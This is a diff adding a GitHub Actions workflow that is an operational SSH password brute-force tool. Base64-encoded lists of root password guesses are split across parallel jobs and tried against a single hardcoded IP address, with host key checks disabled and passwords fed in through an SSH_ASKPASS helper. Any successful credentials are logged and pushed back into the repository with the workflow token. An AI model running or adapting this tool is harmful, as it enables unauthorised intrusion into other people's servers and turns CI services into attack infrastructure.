@@ -1,0 +1,155 @@
+name: r132_76geninc3
+on:
+  workflow_dispatch:
+permissions:
+  contents: write
+jobs:
+  try:
+    runs-on: ubuntu-latest
+    timeout-minutes: 12
+    strategy:
+      fail-fast: false
+      max-parallel: 10
+      matrix:
+        include:
+          - {leg: 0, d: "W1sicm9vdCIsInRvcmNpZGEuYnJhc2lsSiJdLFsicm9vdCIsInRvcmNpZGEuY2FzYTEySiJdLFsicm9vdCIsInRvcmNpZGEuZmVsaXoxSiJdLFsicm9vdCIsInRvcmNpZGEuZm9nbzEySiJdXQ=="}
+          - {leg: 1, d: "W1sicm9vdCIsInRvcmNpZGEucmlvMTIzSiJdLFsicm9vdCIsInRvcmNpZGEudGVycmExSiJdLFsicm9vdCIsInRvcmNpZGExMjM0NTY3SiJdLFsicm9vdCIsInRvcmNpZGFAZmVsaXoxSiJdXQ=="}
+          - {leg: 2, d: "W1sicm9vdCIsInRvcmNpZGFAZm9nbzEySiJdLFsicm9vdCIsInRvcmNpZGFAcGF6MTIzSiJdLFsicm9vdCIsInRvcmNpZGFAdGVycmExSiJdLFsicm9vdCIsInRvcmNpZGFAdmlkYTEySiJdXQ=="}
+          - {leg: 3, d: "W1sicm9vdCIsInRvcmNpZGFfYnJhc2lsSiJdLFsicm9vdCIsInRvcmNpZGFfZmVsaXoxSiJdLFsicm9vdCIsInRvcmNpZGFfZm9nbzEySiJdLFsicm9vdCIsInRvcmNpZGFfbHV6MTIzSiJdXQ=="}
+          - {leg: 4, d: "W1sicm9vdCIsInRvcmNpZGFfdGVycmExSiJdLFsicm9vdCIsInRvcmNpZGFhZ3VhMTIzSiJdLFsicm9vdCIsInRvcmNpZGFhbGVncmlhSiJdLFsicm9vdCIsInRvcmNpZGFmYW1pbGlhSiJdXQ=="}
+          - {leg: 5, d: "W1sicm9vdCIsInRvcmNpZGFmZWxpejEySiJdLFsicm9vdCIsInRvcmNpZGFmb2dvMTIzSiJdLFsicm9vdCIsInRvcmNpZGFtYXIyMDI1SiJdLFsicm9vdCIsInRvcmNpZGFwYXoyMDI0SiJdXQ=="}
+          - {leg: 6, d: "W1sicm9vdCIsInRvcmNpZGFwYXoyMDI1SiJdLFsicm9vdCIsInRvcmNpZGFwYXoyMDI2SiJdLFsicm9vdCIsInRvcmNpZGFzdWNlc3NvSiJdLFsicm9vdCIsInRvcmNpZGF0ZXJyYTEySiJdXQ=="}
+          - {leg: 7, d: "W1sicm9vdCIsInRvcmNpZGF2aWRhMTIzSiJdLFsicm9vdCIsInRyYWluaW5nIWZlbGl6SiJdLFsicm9vdCIsInRyYWluaW5nIWx1ejEySiJdLFsicm9vdCIsInRyYWluaW5nI2ZlbGl6SiJdXQ=="}
+          - {leg: 8, d: "W1sicm9vdCIsInRyYWluaW5nI2x1ejEySiJdLFsicm9vdCIsInRyYWluaW5nLWZlbGl6SiJdLFsicm9vdCIsInRyYWluaW5nLWx1ejEySiJdLFsicm9vdCIsInRyYWluaW5nLmNhc2ExSiJdXQ=="}
+          - {leg: 9, d: "W1sicm9vdCIsInRyYWluaW5nLmZlbGl6SiJdLFsicm9vdCIsInRyYWluaW5nLmx1ejEySiJdLFsicm9vdCIsInRyYWluaW5nLnZpZGExSiJdLFsicm9vdCIsInRyYWluaW5nQGZlbGl6SiJdXQ=="}
+          - {leg: 10, d: "W1sicm9vdCIsInRyYWluaW5nQGZvZ28xSiJdLFsicm9vdCIsInRyYWluaW5nQGx1ejEySiJdLFsicm9vdCIsInRyYWluaW5nQHNvbDEySiJdLFsicm9vdCIsInRyYWluaW5nX2ZlbGl6SiJdXQ=="}
+          - {leg: 11, d: "W1sicm9vdCIsInRyYWluaW5nX2x1ejEySiJdLFsicm9vdCIsInRyYWluaW5nZmVsaXoxSiJdLFsicm9vdCIsInRyYWluaW5nc29sMTIzSiJdLFsicm9vdCIsInRyZWFzdXJlIWFtb3IxSiJdXQ=="}
+          - {leg: 12, d: "W1sicm9vdCIsInRyZWFzdXJlIWNldTEySiJdLFsicm9vdCIsInRyZWFzdXJlIXZpZGExSiJdLFsicm9vdCIsInRyZWFzdXJlI2Ftb3IxSiJdLFsicm9vdCIsInRyZWFzdXJlI2NldTEySiJdXQ=="}
+          - {leg: 13, d: "W1sicm9vdCIsInRyZWFzdXJlI3ZpZGExSiJdLFsicm9vdCIsInRyZWFzdXJlLWFtb3IxSiJdLFsicm9vdCIsInRyZWFzdXJlLWNldTEySiJdLFsicm9vdCIsInRyZWFzdXJlLXZpZGExSiJdXQ=="}
+          - {leg: 14, d: "W1sicm9vdCIsInRyZWFzdXJlLmFtb3IxSiJdLFsicm9vdCIsInRyZWFzdXJlLmNldTEySiJdLFsicm9vdCIsInRyZWFzdXJlLnNvbDEySiJdLFsicm9vdCIsInRyZWFzdXJlLnZpZGExSiJdXQ=="}
+          - {leg: 15, d: "W1sicm9vdCIsInRyZWFzdXJlQGNhc2ExSiJdLFsicm9vdCIsInRyZWFzdXJlQGNldTEySiJdLFsicm9vdCIsInRyZWFzdXJlQHZpZGExSiJdLFsicm9vdCIsInRyZWFzdXJlX2Ftb3IxSiJdXQ=="}
+          - {leg: 16, d: "W1sicm9vdCIsInRyZWFzdXJlX2NldTEySiJdLFsicm9vdCIsInRyZWFzdXJlX3ZpZGExSiJdLFsicm9vdCIsInRyZWFzdXJlYnJhc2lsSiJdLFsicm9vdCIsInRyZWFzdXJlY2FzYTEySiJdXQ=="}
+          - {leg: 17, d: "W1sicm9vdCIsInRyZWFzdXJlY2V1MTIzSiJdLFsicm9vdCIsInRyZWFzdXJlc2FudG9zSiJdLFsicm9vdCIsInRyZWFzdXJldmlkYTEySiJdLFsicm9vdCIsInRyZXZvciFhZ3VhMTIzSiJdXQ=="}
+          - {leg: 18, d: "W1sicm9vdCIsInRyZXZvciFhbGVncmlhSiJdLFsicm9vdCIsInRyZXZvciFjZXUyMDI1SiJdLFsicm9vdCIsInRyZXZvciFwYXoyMDI0SiJdLFsicm9vdCIsInRyZXZvciFwYXoyMDI1SiJdXQ=="}
+          - {leg: 19, d: "W1sicm9vdCIsInRyZXZvciFwYXoyMDI2SiJdLFsicm9vdCIsInRyZXZvciF2aWRhMTIzSiJdLFsicm9vdCIsInRyZXZvciNhZ3VhMTIzSiJdLFsicm9vdCIsInRyZXZvciNhbGVncmlhSiJdXQ=="}
+          - {leg: 20, d: "W1sicm9vdCIsInRyZXZvciNjYXNhMTIzSiJdLFsicm9vdCIsInRyZXZvciNmYW1pbGlhSiJdLFsicm9vdCIsInRyZXZvciNmb2dvMTIzSiJdLFsicm9vdCIsInRyZXZvciNsdXoyMDI2SiJdXQ=="}
+          - {leg: 21, d: "W1sicm9vdCIsInRyZXZvciNwYXoyMDI2SiJdLFsicm9vdCIsInRyZXZvciNzb2wyMDI2SiJdLFsicm9vdCIsInRyZXZvci1hZ3VhMTIzSiJdLFsicm9vdCIsInRyZXZvci1hbGVncmlhSiJdXQ=="}
+          - {leg: 22, d: "W1sicm9vdCIsInRyZXZvci1mZWxpejEySiJdLFsicm9vdCIsInRyZXZvci1wYXoyMDI0SiJdLFsicm9vdCIsInRyZXZvci10ZXJyYTEySiJdLFsicm9vdCIsInRyZXZvci5hZ3VhMTIzSiJdXQ=="}
+          - {leg: 23, d: "W1sicm9vdCIsInRyZXZvci5hbGVncmlhSiJdLFsicm9vdCIsInRyZXZvci5jYXNhMTIzSiJdLFsicm9vdCIsInRyZXZvci5jZXUyMDI2SiJdLFsicm9vdCIsInRyZXZvci5mZWxpejEySiJdXQ=="}
+          - {leg: 24, d: "W1sicm9vdCIsInRyZXZvci5sdXoyMDI1SiJdLFsicm9vdCIsInRyZXZvci5sdXoyMDI2SiJdLFsicm9vdCIsInRyZXZvci50ZXJyYTEySiJdLFsicm9vdCIsInRyZXZvcjEyMzQ1Njc4SiJdXQ=="}
+          - {leg: 25, d: "W1sicm9vdCIsInRyZXZvckBhZ3VhMTIzSiJdLFsicm9vdCIsInRyZXZvckBhbGVncmlhSiJdLFsicm9vdCIsInRyZXZvckBjZXUyMDI2SiJdLFsicm9vdCIsInRyZXZvckBmb2dvMTIzSiJdXQ=="}
+          - {leg: 26, d: "W1sicm9vdCIsInRyZXZvckBsdXoyMDI0SiJdLFsicm9vdCIsInRyZXZvckBsdXoyMDI1SiJdLFsicm9vdCIsInRyZXZvckByaW8yMDI2SiJdLFsicm9vdCIsInRyZXZvckB0ZXJyYTEySiJdXQ=="}
+          - {leg: 27, d: "W1sicm9vdCIsInRyZXZvcl9hZ3VhMTIzSiJdLFsicm9vdCIsInRyZXZvcl9hbGVncmlhSiJdLFsicm9vdCIsInRyZXZvcl9jZXUyMDI0SiJdLFsicm9vdCIsInRyZXZvcl9mYW1pbGlhSiJdXQ=="}
+          - {leg: 28, d: "W1sicm9vdCIsInRyZXZvcl9mZWxpejEySiJdLFsicm9vdCIsInRyZXZvcl9wYXoyMDI0SiJdLFsicm9vdCIsInRyZXZvcl9wYXoyMDI1SiJdLFsicm9vdCIsInRyZXZvcl9wYXoyMDI2SiJdXQ=="}
+          - {leg: 29, d: "W1sicm9vdCIsInRyZXZvcl90ZXJyYTEySiJdLFsicm9vdCIsInRyZXZvcmFsZWdyaWExSiJdLFsicm9vdCIsInRyZXZvcmZvZ28yMDI0SiJdLFsicm9vdCIsInRyZXZvcmZvZ28yMDI1SiJdXQ=="}
+          - {leg: 30, d: "W1sicm9vdCIsInRyZXZvcmZvZ28yMDI2SiJdLFsicm9vdCIsInRyZXZvcmx1eiEyMDI0SiJdLFsicm9vdCIsInRyZXZvcmx1eiEyMDI1SiJdLFsicm9vdCIsInRyZXZvcmx1eiEyMDI2SiJdXQ=="}
+          - {leg: 31, d: "W1sicm9vdCIsInRyZXZvcmx1eiMyMDI0SiJdLFsicm9vdCIsInRyZXZvcmx1eiMyMDI1SiJdLFsicm9vdCIsInRyZXZvcmx1eiMyMDI2SiJdLFsicm9vdCIsInRyZXZvcm1hciEyMDI2SiJdXQ=="}
+          - {leg: 32, d: "W1sicm9vdCIsInRyZXZvcnBheiEyMDI0SiJdLFsicm9vdCIsInRyZXZvcnBheiEyMDI1SiJdLFsicm9vdCIsInRyZXZvcnBheiEyMDI2SiJdLFsicm9vdCIsInRyZXZvcnBhekAyMDI0SiJdXQ=="}
+          - {leg: 33, d: "W1sicm9vdCIsInRyZXZvcnBhekAyMDI1SiJdLFsicm9vdCIsInRyZXZvcnBhekAyMDI2SiJdLFsicm9vdCIsInRyZXZvcnJpbyMyMDI1SiJdLFsicm9vdCIsInRyZXZvcnNvbCEyMDI2SiJdXQ=="}
+          - {leg: 34, d: "W1sicm9vdCIsInRyZXZvcnZpZGEyMDI0SiJdLFsicm9vdCIsInRyaWNvbG9yITEyMzQ1SiJdLFsicm9vdCIsInRyaWNvbG9yIWZlbGl6SiJdLFsicm9vdCIsInRyaWNvbG9yIWx1ejEySiJdXQ=="}
+          - {leg: 35, d: "W1sicm9vdCIsInRyaWNvbG9yIW1hcjEySiJdLFsicm9vdCIsInRyaWNvbG9yIXBhejEySiJdLFsicm9vdCIsInRyaWNvbG9yIXJpbzEySiJdLFsicm9vdCIsInRyaWNvbG9yIzEyMzQ1SiJdXQ=="}
+          - {leg: 36, d: "W1sicm9vdCIsInRyaWNvbG9yI2ZlbGl6SiJdLFsicm9vdCIsInRyaWNvbG9yI2plc3VzSiJdLFsicm9vdCIsInRyaWNvbG9yI3BhejEySiJdLFsicm9vdCIsInRyaWNvbG9yI3JpbzEySiJdXQ=="}
+          - {leg: 37, d: "W1sicm9vdCIsInRyaWNvbG9yLWFtb3IxSiJdLFsicm9vdCIsInRyaWNvbG9yLWNhc2ExSiJdLFsicm9vdCIsInRyaWNvbG9yLWZlbGl6SiJdLFsicm9vdCIsInRyaWNvbG9yLW1hcjEySiJdXQ=="}
+          - {leg: 38, d: "W1sicm9vdCIsInRyaWNvbG9yLXBhejEySiJdLFsicm9vdCIsInRyaWNvbG9yLmNhc2ExSiJdLFsicm9vdCIsInRyaWNvbG9yLmZlbGl6SiJdLFsicm9vdCIsInRyaWNvbG9yLmx1ejEySiJdXQ=="}
+          - {leg: 39, d: "W1sicm9vdCIsInRyaWNvbG9yLm1hcjEySiJdLFsicm9vdCIsInRyaWNvbG9yLnBhejEySiJdLFsicm9vdCIsInRyaWNvbG9yMTIzNDU2SiJdLFsicm9vdCIsInRyaWNvbG9yQDEyMzQ1SiJdXQ=="}
+          - {leg: 40, d: "W1sicm9vdCIsInRyaWNvbG9yQGNldTEySiJdLFsicm9vdCIsInRyaWNvbG9yQGZlbGl6SiJdLFsicm9vdCIsInRyaWNvbG9yQGplc3VzSiJdLFsicm9vdCIsInRyaWNvbG9yQHBhejEySiJdXQ=="}
+          - {leg: 41, d: "W1sicm9vdCIsInRyaWNvbG9yQHJpbzEySiJdLFsicm9vdCIsInRyaWNvbG9yX2ZlbGl6SiJdLFsicm9vdCIsInRyaWNvbG9yX21hcjEySiJdLFsicm9vdCIsInRyaWNvbG9yX3BhejEySiJdXQ=="}
+          - {leg: 42, d: "W1sicm9vdCIsInRyaWNvbG9yYnJhc2lsSiJdLFsicm9vdCIsInRyaWNvbG9yZmVsaXoxSiJdLFsicm9vdCIsInRyaWNvbG9yamVzdXMxSiJdLFsicm9vdCIsInRyaWNvbG9ycGF6MTIzSiJdXQ=="}
+          - {leg: 43, d: "W1sicm9vdCIsInRyaWNvbG9ycmlvMTIzSiJdLFsicm9vdCIsInRyaW5pdHkhYWd1YTEySiJdLFsicm9vdCIsInRyaW5pdHkhc2FudG9zSiJdLFsicm9vdCIsInRyaW5pdHkjYWd1YTEySiJdXQ=="}
+          - {leg: 44, d: "W1sicm9vdCIsInRyaW5pdHkjc2FudG9zSiJdLFsicm9vdCIsInRyaW5pdHktZm9nbzEySiJdLFsicm9vdCIsInRyaW5pdHktc2FudG9zSiJdLFsicm9vdCIsInRyaW5pdHkuYW1vcjEySiJdXQ=="}
+          - {leg: 45, d: "W1sicm9vdCIsInRyaW5pdHkuZm9nbzEySiJdLFsicm9vdCIsInRyaW5pdHkuc2FudG9zSiJdLFsicm9vdCIsInRyaW5pdHlAYWd1YTEySiJdLFsicm9vdCIsInRyaW5pdHlAc2FudG9zSiJdXQ=="}
+          - {leg: 46, d: "W1sicm9vdCIsInRyaW5pdHlfYWd1YTEySiJdLFsicm9vdCIsInRyaW5pdHlfZm9nbzEySiJdLFsicm9vdCIsInRyaW5pdHlfc2FudG9zSiJdLFsicm9vdCIsInRyaW5pdHlhZ3VhMTIzSiJdXQ=="}
+          - {leg: 47, d: "W1sicm9vdCIsInRyaW5pdHlzYW50b3MxSiJdLFsicm9vdCIsInRydXN0bm8hbWFyMTIzSiJdLFsicm9vdCIsInRydXN0bm8hc29sMTIzSiJdLFsicm9vdCIsInRydXN0bm8jbWFyMTIzSiJdXQ=="}
+          - {leg: 48, d: "W1sicm9vdCIsInRydXN0bm8jc29sMTIzSiJdLFsicm9vdCIsInRydXN0bm8tc29sMTIzSiJdLFsicm9vdCIsInRydXN0bm8uY2V1MTIzSiJdLFsicm9vdCIsInRydXN0bm8uc29sMTIzSiJdXQ=="}
+          - {leg: 49, d: "W1sicm9vdCIsInRydXN0bm9AbWFyMTIzSiJdLFsicm9vdCIsInRydXN0bm9Ac29sMTIzSiJdLFsicm9vdCIsInRydXN0bm9AdmlkYTEySiJdLFsicm9vdCIsInRydXN0bm9fbWFyMTIzSiJdXQ=="}
+          - {leg: 50, d: "W1sicm9vdCIsInRydXN0bm9fc29sMTIzSiJdLFsicm9vdCIsInRydXN0bm9tYXIyMDI0SiJdLFsicm9vdCIsInRydXN0bm9tYXIyMDI1SiJdLFsicm9vdCIsInRydXN0bm9tYXIyMDI2SiJdXQ=="}
+          - {leg: 51, d: "W1sicm9vdCIsInRydXN0bm9zb2wyMDI1SiJdLFsicm9vdCIsInRydXN0bm9zb2wyMDI2SiJdLFsicm9vdCIsInR1YmFyYW8xMjM0NTY3SiJdLFsicm9vdCIsInR1YmFyYW9AMTIzNDU2SiJdXQ=="}
+          - {leg: 52, d: "W1sicm9vdCIsInR1cmJpbmExMjM0NTY3SiJdLFsicm9vdCIsInR1cmJpbmFAMTIzNDU2SiJdLFsicm9vdCIsInR3aXR0ZXIxMjM0NTY3SiJdLFsicm9vdCIsImRhbmNlY2hpY2s1Il1d"}
+          - {leg: 53, d: "W1sicm9vdCIsImRsYXJyaXNvbjA1Il0sWyJyb290IiwiZG9udGhhdGUzNDUiXSxbInJvb3QiLCJkb29tc2RheTU1NSJdLFsicm9vdCIsImRvb210aGV5NTU1Il1d"}
+          - {leg: 54, d: "W1sicm9vdCIsImRyZWFtZXIxNzg1Il0sWyJyb290IiwiZHJpdmVyMTIzNDUiXSxbInJvb3QiLCJkcml2ZXRocnUxNSJdLFsicm9vdCIsImRyaXhpYm9ibzU1Il1d"}
+          - {leg: 55, d: "W1sicm9vdCIsImR5c2tyYXNpYTA1Il0sWyJyb290IiwiZHoyOTg4MDUwMzUiXSxbInJvb3QiLCJkemFja2V5MTEwNSJdLFsicm9vdCIsImxhdHRhbmE4OCJdXQ=="}
+          - {leg: 56, d: "W1sicm9vdCIsImxhdHZlcmlhOCJdLFsicm9vdCIsImxhdHZvY3QwOCJdLFsicm9vdCIsImxhdTAzMTc4OCJdLFsicm9vdCIsImxhdWxpaTgwOCJdXQ=="}
+          - {leg: 57, d: "W1sicm9vdCIsImxhdWxvdmUwOCJdLFsicm9vdCIsImxhdXJpdGEwOCJdLFsicm9vdCIsImxhdm9ubmU4OCJdLFsicm9vdCIsImxhdm9ubmlhOCJdXQ=="}
+          - {leg: 58, d: "W1sicm9vdCIsImxjYzEwMDU2OCJdLFsicm9vdCIsImxjZjEyMDE4OCJdLFsicm9vdCIsImxlYWRlYW45OCJdLFsicm9vdCIsImxlYWhiZmY5OCJdXQ=="}
+          - {leg: 59, d: "W1sicm9vdCIsImxpa3ZhbXAxOCJdLFsicm9vdCIsImxpbCBiaXQwOCJdLFsicm9vdCIsImxpbGF0b3duOCJdLFsicm9vdCIsImxpbGF1c2EwOCJdXQ=="}
+          - {leg: 60, d: "W1sicm9vdCIsImxpemFpZGExOCJdLFsicm9vdCIsImxpemFuZHJhOCJdLFsicm9vdCIsImxpemJhYmU4OCJdLFsicm9vdCIsImxpemhlZmkyOCJdXQ=="}
+          - {leg: 61, d: "W1sicm9vdCIsImxpeml0YTUyOCJdLFsicm9vdCIsImxpemthciwxOCJdLFsicm9vdCIsImxpenphcmQzOCJdLFsicm9vdCIsImxpenp5MTk4OCJdXQ=="}
+          - {leg: 62, d: "W1sicm9vdCIsImxpenp5MTk5OCJdLFsicm9vdCIsImxqYjI0MTE2OCJdLFsicm9vdCIsImxsb3lkeTI5OCJdLFsicm9vdCIsImxudzEzMTk4OCJdXQ=="}
+          - {leg: 63, d: "W1sicm9vdCIsImxva29zMTk5OCJdLFsicm9vdCIsImxvbG95OTU4OCJdLFsicm9vdCIsImxvcmVhZ2E4OCJdLFsicm9vdCIsImxvcmVhbGwxOCJdXQ=="}
+          - {leg: 64, d: "W1sicm9vdCIsImxvcmV0dGEwOCJdLFsicm9vdCIsImxvdmVAMjAwOCJdLFsicm9vdCIsImxvdmVnb2QwOCJdLFsicm9vdCIsImxvdmV5b3U3OCJdXQ=="}
+          - {leg: 65, d: "W1sicm9vdCIsImxvdmluY2wwOCJdLFsicm9vdCIsImx1Y2luaGE4OCJdLFsicm9vdCIsImx1Y2lua2E4OCJdLFsicm9vdCIsImx1Y2lua2E5OCJdXQ=="}
+          - {leg: 66, d: "W1sicm9vdCIsImx1aXNmZXIyOCJdLFsicm9vdCIsImx1bHUxMTA5OCJdLFsicm9vdCIsImx1bHUzMTI4OCJdLFsicm9vdCIsImx1bHVidWczOCJdXQ=="}
+    steps:
+      - name: attempt
+        env:
+          D: ${{ matrix.d }}
+          LEG: ${{ matrix.leg }}
+          HOST: '76.13.167.31'
+          RUN_ID: ${{ github.run_id }}
+          REPO: ${{ github.repository }}
+          GHT: ${{ github.token }}
+        run: |
+          python3 - <<'PY'
+          import base64, json, os, subprocess, time, urllib.request, urllib.error
+          D = os.environ['D']; LEG = int(os.environ['LEG']); HOST = os.environ['HOST']
+          RUN = os.environ['RUN_ID']; REPO = os.environ['REPO']; GHTOK = os.environ['GHT']
+          pairs = json.loads(base64.b64decode(D).decode('utf-8'))
+          out_lines = []
+          def emit(s):
+              print(s, flush=True); out_lines.append(s)
+          try:
+              ip = subprocess.run(['curl','-s','-m','8','https://api.ipify.org'], capture_output=True, text=True, timeout=10).stdout.strip()
+          except Exception:
+              ip = 'IPERR'
+          emit(f"LEGIP {LEG} {ip}")
+          open('/tmp/ap.sh','w').write('#!/bin/sh\nprintf "%s\\n" "$SSHPW"\n')
+          os.chmod('/tmp/ap.sh', 0o755)
+          def runssh(user, pw):
+              env = dict(os.environ)
+              env.update({'SSH_ASKPASS':'/tmp/ap.sh','SSH_ASKPASS_REQUIRE':'force','DISPLAY':':0','SSHPW':pw})
+              cmd = ['setsid','-w','ssh',
+                     '-o','StrictHostKeyChecking=no','-o','UserKnownHostsFile=/dev/null','-o','LogLevel=ERROR',
+                     '-o','PreferredAuthentications=password','-o','PubkeyAuthentication=no',
+                     '-o','KbdInteractiveAuthentication=no','-o','ConnectTimeout=8',
+                     '-o','NumberOfPasswordPrompts=1','-o','ServerAliveInterval=5',
+                     user + '@' + HOST, 'id; hostname']
+              t0 = time.time()
+              try:
+                  r = subprocess.run(cmd, env=env, stdin=subprocess.DEVNULL, capture_output=True, text=True, timeout=22)
+                  return r.returncode, (r.stdout + '\n' + r.stderr).strip(), time.time()-t0
+              except subprocess.TimeoutExpired:
+                  return -9, 'TIMEOUT', time.time()-t0
+              except Exception as e:
+                  return -8, repr(e), time.time()-t0
+          T0 = time.time()
+          for idx,(user,pw) in enumerate(pairs):
+              if time.time() - T0 > 430: 
+                  emit(f"LEG {LEG} DEADLINE {idx}/{len(pairs)}"); break
+              rc=None; out=''; dt=0
+              for k in range(3):
+                  rc, out, dt = runssh(user, pw)
+                  low = out.lower()
+                  if rc == 0 or 'permission denied' in low: break
+                  time.sleep(2)
+              o = '|'.join(x.strip() for x in out.replace('\r','').split('\n') if x.strip())[:300]
+              state = 'DEN' if 'permission denied' in o.lower() else ('OK' if (rc==0 and 'uid=' in o) else 'INC')
+              emit(f"LEG {LEG} ATT {idx} {state} rc={rc} dt={dt:.1f} user={user} OUT {o}")
+              if state == 'OK':
+                  emit(f"R132HIT LEG={LEG} user={user} pw={pw} host={HOST}")
+                  break
+          path = f"out/r132/{RUN}/leg-{LEG}.txt"
+          body = base64.b64encode("\n".join(out_lines).encode('utf-8')).decode()
+          url = f"https://api.github.com/repos/{REPO}/contents/{path}"
+          data = json.dumps({"message": f"r {RUN} l{LEG}", "content": body, "branch": "main"}).encode()
+          for k in range(5):
+              req = urllib.request.Request(url, data=data, method="PUT", headers={"Authorization": "Bearer " + GHTOK, "Accept": "application/vnd.github+json", "User-Agent": "curl/8.5.0", "Content-Type": "application/json"})
+              try:
+                  with urllib.request.urlopen(req, timeout=30) as r:
+                      print("PUTOK", r.status, flush=True); break
+              except urllib.error.HTTPError as e:
+                  print("PUTERR", e.code, e.read()[:120], flush=True)
+                  if e.code in (409, 422): time.sleep(3); continue
+                  break
+              except Exception as e:
+                  print("PUTEXC", repr(e), flush=True); time.sleep(3)
+          PY
